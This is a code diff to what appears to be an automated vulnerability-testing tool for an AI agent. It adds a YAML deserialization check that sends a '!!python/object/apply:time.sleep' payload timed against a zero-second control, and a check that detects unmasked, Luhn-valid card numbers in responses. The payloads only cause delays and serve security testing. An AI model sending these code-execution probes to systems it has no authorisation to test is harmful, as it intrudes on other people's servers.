@@ -768,39 +768,124 @@ def _harmless_gadget() -> bytes:
     return pickle.dumps(_Gadget())
 
 
+def _timing_gadget_oracle(send: Callable[[object], Resp], sleep_payload: object, harmless_payload: object,
+                          kind: str, fmt: str, seconds: float, repeats: int) -> OracleResult:
+    """Shared timing-differential core for code-on-parse bugs (pickle, YAML, ...). `send(payload)` delivers one payload
+    and returns the response. The sleeping payload invokes sleep(`seconds`) if and only if the server EXECUTES a function
+    named inside the parsed data; a same-shape harmless payload (instant) is the control, so a slow response from parsing
+    any object is not mistaken for a confirmation. Confirmed only when the sleeper takes most of `seconds` longer than both
+    the baseline and the control, every time - a plain/safe parser never runs the named function, so it cannot be made to wait."""
+    noise = []
+    for _ in range(_DESERIALIZATION_NOISE_SAMPLES):
+        t0 = time.monotonic()
+        send(harmless_payload)
+        noise.append(time.monotonic() - t0)
+    baseline = max(noise)
+    if baseline > seconds * 0.3:
+        return OracleResult("not_confirmed", kind,
+                            f"the baseline response already takes {baseline:.1f}s on its own; a {seconds:.0f}s delay would not be a clean signal")
+    for _ in range(repeats):
+        t0 = time.monotonic()
+        send(sleep_payload)
+        hit_elapsed = time.monotonic() - t0
+        t1 = time.monotonic()
+        send(harmless_payload)
+        ctrl_elapsed = time.monotonic() - t1
+        if hit_elapsed < baseline + seconds * 0.6 or ctrl_elapsed > baseline + seconds * 0.3:
+            return OracleResult("not_confirmed", kind,
+                                f"a {fmt} payload invoking sleep({seconds:.0f}) took {hit_elapsed:.1f}s and a same-shape harmless one took "
+                                f"{ctrl_elapsed:.1f}s (baseline {baseline:.1f}s): no clean separation")
+    return OracleResult("confirmed", kind,
+                        f"a {fmt} payload that invokes sleep({seconds:.0f}) made the response take {seconds:.0f}s longer than the baseline, "
+                        f"{repeats}/{repeats} times, while a same-shape harmless payload did not: the server executed a function named inside "
+                        f"the {fmt} it parsed")
+
+
 def insecure_deserialization(send: Callable[[bytes], Resp], seconds: float = _DESERIALIZATION_DELAY, repeats: int = REPEATS) -> OracleResult:
     """`send(payload)` posts raw bytes as the body (e.g. to an endpoint that calls pickle.loads on it) and returns the response. A gadget
     object whose __reduce__ calls time.sleep(seconds) on unpickling is the payload - never a destructive action, only a delay that only
     code execution can produce; a harmless gadget of the same shape (__reduce__ to len()) is the control, so a slow response from
-    deserialising ANY object does not look like a confirmation. Confirmed when the sleeping payload consistently takes most of `seconds`
-    longer than both the baseline and the harmless gadget, every time: a plain parser (json, a safe loader) never executes the function
-    named inside the bytes, so it cannot be made to wait on command."""
-    harmless = _harmless_gadget()
-    noise = []
-    for _ in range(_DESERIALIZATION_NOISE_SAMPLES):
-        t0 = time.monotonic()
-        send(harmless)
-        noise.append(time.monotonic() - t0)
-    baseline = max(noise)
-    if baseline > seconds * 0.3:
-        return OracleResult("not_confirmed", "unsafe_deserialization_gadget_executed",
-                            f"the baseline response already takes {baseline:.1f}s on its own; a {seconds:.0f}s delay would not be a clean signal")
-    payload = _sleep_gadget(seconds)
-    for _ in range(repeats):
-        t0 = time.monotonic()
-        send(payload)
-        hit_elapsed = time.monotonic() - t0
-        t1 = time.monotonic()
-        send(harmless)
-        ctrl_elapsed = time.monotonic() - t1
-        if hit_elapsed < baseline + seconds * 0.6 or ctrl_elapsed > baseline + seconds * 0.3:
-            return OracleResult("not_confirmed", "unsafe_deserialization_gadget_executed",
-                                f"a gadget calling time.sleep({seconds:.0f}) took {hit_elapsed:.1f}s and a harmless gadget of the same shape took "
-                                f"{ctrl_elapsed:.1f}s (baseline {baseline:.1f}s): no clean separation")
-    return OracleResult("confirmed", "unsafe_deserialization_gadget_executed",
-                        f"a pickle whose __reduce__ calls time.sleep({seconds:.0f}) made the response take {seconds:.0f}s longer than the baseline, "
-                        f"{repeats}/{repeats} times, while a harmless gadget of the same shape did not: the server executed a function named inside "
-                        "the bytes it deserialised")
+    deserialising ANY object does not look like a confirmation."""
+    return _timing_gadget_oracle(send, _sleep_gadget(seconds), _harmless_gadget(),
+                                 "unsafe_deserialization_gadget_executed", "pickle", seconds, repeats)
+
+
+def _yaml_sleep_payload(seconds: float) -> str:
+    """A YAML document that, under an unsafe loader (PyYAML's yaml.load before 5.1, or FullLoader-less load), constructs an object by
+    calling time.sleep(seconds) - the canonical `!!python/object/apply` tag. Only a loader that executes tags named in the data runs it."""
+    return f"!!python/object/apply:time.sleep [{seconds}]\n"
+
+
+def _yaml_harmless_payload() -> str:
+    """The same `!!python/object/apply:time.sleep` shape but with argument 0: instant, inert, and - being the SAME call - it proves a
+    confirmed timing gap comes from the argument the server actually ran, not merely from constructing an apply node."""
+    return "!!python/object/apply:time.sleep [0]\n"
+
+
+def yaml_deserialization(send: Callable[[str], Resp], seconds: float = _DESERIALIZATION_DELAY, repeats: int = REPEATS) -> OracleResult:
+    """`send(yaml_text)` delivers a YAML document (as a body param, a multipart file, or a raw body - the caller decides how) to an
+    endpoint that calls yaml.load on it, and returns the response. A `!!python/object/apply:time.sleep [seconds]` document is the payload;
+    the same tag with argument 0 is the instant control. Confirmed only when the sleeping document consistently delays the response and the
+    zero-second one does not: a safe loader (safe_load / FullLoader) ignores the apply tag and cannot be made to wait. CWE-502, the YAML
+    counterpart of insecure_deserialization (which only covers pickle)."""
+    return _timing_gadget_oracle(send, _yaml_sleep_payload(seconds), _yaml_harmless_payload(),
+                                 "unsafe_yaml_deserialization", "YAML", seconds, repeats)
+
+
+def _luhn_ok(digits: str) -> bool:
+    """The Luhn check digit algorithm (ISO/IEC 7812): every real payment-card number satisfies it. Used to tell a card number
+    apart from an arbitrary run of digits, so detection is arithmetic, not a guess."""
+    total, alt = 0, False
+    for ch in reversed(digits):
+        n = ord(ch) - 48
+        if alt:
+            n *= 2
+            if n > 9:
+                n -= 9
+        total += n
+        alt = not alt
+    return total % 10 == 0
+
+
+# A run of 13-19 digits (optionally grouped by single spaces or dashes), not touching other digits. Card length range.
+_CARD_RE = re.compile(r"(?<![0-9])(?:[0-9][ -]?){13,19}(?![0-9])")
+
+
+def _find_card(body: str) -> str | None:
+    """Return the first substring of `body` that looks like a real, unmasked payment-card number: 13-19 digits, a Major Industry
+    Identifier first digit of 3-6 (travel/Visa/Mastercard/Discover - the range real cards use), and a valid Luhn check digit.
+    Prefix + length + Luhn together is the standard card-detection heuristic (what DLP tools use); it will not fire on an ordinary
+    id or amount, which almost never satisfies Luhn AND starts 3-6 AND is that long."""
+    for m in _CARD_RE.finditer(body):
+        digits = m.group().replace(" ", "").replace("-", "")
+        if 13 <= len(digits) <= 19 and digits[0] in "3456" and _luhn_ok(digits):
+            return digits
+    return None
+
+
+def sensitive_data_exposure(send: Callable[[], Resp], marker: str = "", repeats: int = REPEATS) -> OracleResult:
+    """`send()` fetches a response; confirmed when it returns sensitive data in clear - either a full, unmasked, Luhn-valid payment
+    card number (PAN), or, if `marker` is given, that exact literal (a key, hash, SSN, or other secret the agent already knows is
+    sensitive and should not be in a body). A PAN handed back unmasked is CWE-200/312 whoever reads it; the Luhn + prefix + length
+    test makes PAN detection deterministic rather than a guess. Re-read `repeats` times and confirmed only if the SAME value comes
+    back each time, so a number that appears once by coincidence is never taken for a stably stored secret."""
+    found: str | None = None
+    for _ in range(max(1, repeats)):
+        r = send()
+        body = r.text or ""
+        hit = marker if (marker and marker in body) else _find_card(body)
+        if not hit:
+            return OracleResult("not_confirmed", "sensitive_data_exposed",
+                                "no unmasked card number" + (" or given marker" if marker else "") + " found in the response")
+        if found is not None and found != hit:
+            return OracleResult("not_confirmed", "sensitive_data_exposed",
+                                "a different value matched on re-read: not a stable stored secret")
+        found = hit
+    assert found is not None
+    shown = found if (marker and found == marker) else (found[:6] + "…" + found[-4:])   # mask the PAN in our OWN report
+    what = "the sensitive marker" if (marker and found == marker) else "a full, unmasked, Luhn-valid card number"
+    return OracleResult("confirmed", "sensitive_data_exposed",
+                        f"the response returns {what} in clear ({shown}): sensitive data exposed, CWE-200/312")
 
 
 def graphql_introspection(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
@@ -1306,7 +1391,7 @@ KINDS = ("reflection", "sql_boolean", "cross_identity_read", "cross_identity_wri
          "insecure_deserialization", "template_injection", "open_redirect", "path_traversal", "command_injection", "xxe", "xpath_injection", "ssrf",
          "jwt_signature_not_verified", "jwt_weak_key_forgery", "graphql_introspection", "graphql_mutation_over_get", "trusted_header_bypass",
          "host_header_poisoning", "mass_assignment", "stored_xss", "sequential_idor", "padding_oracle", "path_traversal_known_file",
-         "cookie_missing_secure_flag")
+         "cookie_missing_secure_flag", "yaml_deserialization", "sensitive_data_exposure")
 
 
 # The single CWE each oracle kind proves, for code that must name a weakness class without a model in the loop -
@@ -1323,7 +1408,8 @@ KIND_CWE = {
     "mass_assignment": "CWE-915", "trusted_header_bypass": "CWE-290", "padding_oracle": "CWE-347",
     "jwt_signature_not_verified": "CWE-347", "jwt_weak_key_forgery": "CWE-347",
     "graphql_introspection": "CWE-200", "graphql_mutation_over_get": "CWE-352",
-    "cookie_missing_secure_flag": "CWE-614",
+    "cookie_missing_secure_flag": "CWE-614", "yaml_deserialization": "CWE-502",
+    "sensitive_data_exposure": "CWE-200",
 }
 assert set(KIND_CWE) == set(KINDS), "KIND_CWE must cover exactly the oracle KINDS"
 
@@ -1464,6 +1550,26 @@ def oracle_tool(http):
         elif kind == "insecure_deserialization":
             content_type = str(args.get("content_type", "application/octet-stream"))
             res = insecure_deserialization(lambda payload: call_raw(who, method, path, payload, content_type, ids))
+        elif kind == "yaml_deserialization":
+            # Deliver the YAML three ways, the caller's choice: file_field = a multipart upload (e.g. vulnerable_flask_app's
+            # /yaml_hammer reads request.files['file']); param = an ordinary body/query parameter; otherwise a raw body.
+            file_field = str(args.get("file_field", "")).strip()
+            m = (method if method != "GET" else "POST")
+
+            def send_yaml(text: str, _m=m, _ff=file_field) -> Resp:
+                if _ff:
+                    boundary = "----secaiYAML" + canary()
+                    filename = str(args.get("filename", "payload.yaml"))
+                    body = (f"--{boundary}\r\nContent-Disposition: form-data; name=\"{_ff}\"; filename=\"{filename}\"\r\n"
+                            "Content-Type: application/x-yaml\r\n\r\n").encode() + text.encode() + f"\r\n--{boundary}--\r\n".encode()
+                    return call_raw(who, _m, path, body, f"multipart/form-data; boundary={boundary}", ids)
+                if param:
+                    return call(who, _m, path, {param: text}, ids)
+                return call_raw(who, _m, path, text.encode(), str(args.get("content_type", "application/x-yaml")), ids)
+            res = yaml_deserialization(send_yaml)
+        elif kind == "sensitive_data_exposure":
+            res = sensitive_data_exposure(lambda: call(who, method, path, {param: args["value"]} if param and args.get("value") is not None else {}, ids),
+                                          marker=str(args.get("marker", "")))
         elif kind == "graphql_introspection":
             res = graphql_introspection(lambda q: call(who, "POST", path, {"query": q}, ids))
         elif kind == "graphql_mutation_over_get":
@@ -1643,6 +1749,14 @@ def oracle_tool(http):
                 "insecure_deserialization (path/method takes a raw body that Python's pickle.loads might turn into live objects - only pickle is tested, not YAML or other formats: sends a harmless "
                 "gadget object timed against a control gadget of the same shape; confirmed only by a consistent multi-second delay that proves code ran, never by touching "
                 "the target's data; needs path, method; content_type if not application/octet-stream). "
+                "yaml_deserialization (path/method takes a YAML document the server passes to yaml.load - the YAML counterpart of insecure_deserialization: "
+                "sends a `!!python/object/apply:time.sleep` document timed against the same tag with argument 0; confirmed only by a consistent multi-second "
+                "delay, never by touching data. Deliver it with file_field for a multipart upload (e.g. /yaml_hammer reads request.files['file'] - use "
+                "file_field=\"file\"), or param for a body/query field, or neither for a raw body; needs path, method). "
+                "sensitive_data_exposure (path/method returns a response; confirmed if it contains a full, unmasked, Luhn-valid payment-card number, or the "
+                "exact `marker` literal you give for another known secret - a value that should never be in a body; re-read to require the SAME value twice. "
+                "Use it on a record route like /get/<id> to show a PAN handed back in clear; needs path; param+value if a parameter selects the record; marker "
+                "to look for a specific secret instead of a card). "
                 "graphql_introspection (path is a GraphQL endpoint: the __schema query is sent as a real request, confirmed only if it returns real "
                 "type/field names and a control naming a field that cannot exist errors; needs path). graphql_mutation_over_get (path is a GraphQL "
                 "endpoint: sends a harmless mutation as a GET request instead of POST - confirmed if it executes, which is CSRF-class regardless of "
@@ -1703,4 +1817,5 @@ def oracle_tool(http):
                         block_size={"type": "string", "optional": True}, tries={"type": "string", "optional": True},
                         full_decrypt={"type": "boolean", "optional": True}, forge_plaintext={"type": "string", "optional": True},
                         max_oracle_requests={"type": "string", "optional": True},
+                        file_field={"type": "string", "optional": True}, filename={"type": "string", "optional": True},
                         target_path={"type": "string", "optional": True}), handler)
